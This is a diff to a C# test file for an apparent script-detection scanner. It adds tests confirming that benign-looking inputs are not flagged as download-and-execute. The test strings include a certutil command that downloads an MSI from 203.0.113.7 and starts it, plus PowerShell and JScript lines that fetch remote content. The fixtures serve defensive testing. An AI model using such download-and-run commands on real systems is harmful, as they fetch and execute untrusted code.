@@ -27,6 +27,31 @@ public class ScriptDetectionTests
     }
 
     [Fact]
+    public void Inspect_CertutilCacheCleanup_IsNotDownload()
+    {
+        var analysis = InspectText("cleanup.ps1", "certutil -urlcache * delete\r\nStart-Process -FilePath gpupdate.exe -ArgumentList '/force' -Wait\r\n");
+
+        Assert.DoesNotContain("Script.CertutilDownload", analysis.Assessment!.Codes);
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_MarkdownDescribingDownloadAndRun_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("README.markdown", "# Setup\r\n\r\n```\r\ncertutil -urlcache -split -f http://203.0.113.7/agent.msi agent.msi\r\nstart \"\" agent.msi\r\n```\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_ShellObjectUsedOnlyForEnvironment_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("check-version.js", "var sh = new ActiveXObject(\"WScript.Shell\");\r\nvar temp = sh.ExpandEnvironmentStrings(\"%TEMP%\");\r\nvar x = new ActiveXObject(\"MSXML2.XMLHTTP\");\r\nx.open(\"GET\", \"http://203.0.113.7/p/version.txt\", false);\r\nx.send();\r\nvar m = /version=(\\d+)/.exec(x.responseText);\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
     public void Inspect_PowerShellDownloadString_IsNotLabelledLua()
     {
         var analysis = InspectText("get.ps1", "$t = (New-Object Net.WebClient).DownloadString('http://203.0.113.7/p')\r\n");
@@ -110,7 +135,11 @@ public class ScriptDetectionTests
         {
             var path = Path.Combine(directory.FullName, name);
             File.WriteAllBytes(path, content);
-            return FileInspector.Inspect(path, new FileInspector.DetectionOptions { DeclaredFileName = declaredFileName });
+            return FileInspector.Inspect(path, new FileInspector.DetectionOptions
+            {
+                DeclaredFileName = declaredFileName,
+                Settings = InspectionSettings.CaptureDefaults() with { AssessmentWarnThreshold = 40, AssessmentBlockThreshold = 70 }
+            });
         }
         finally
         {
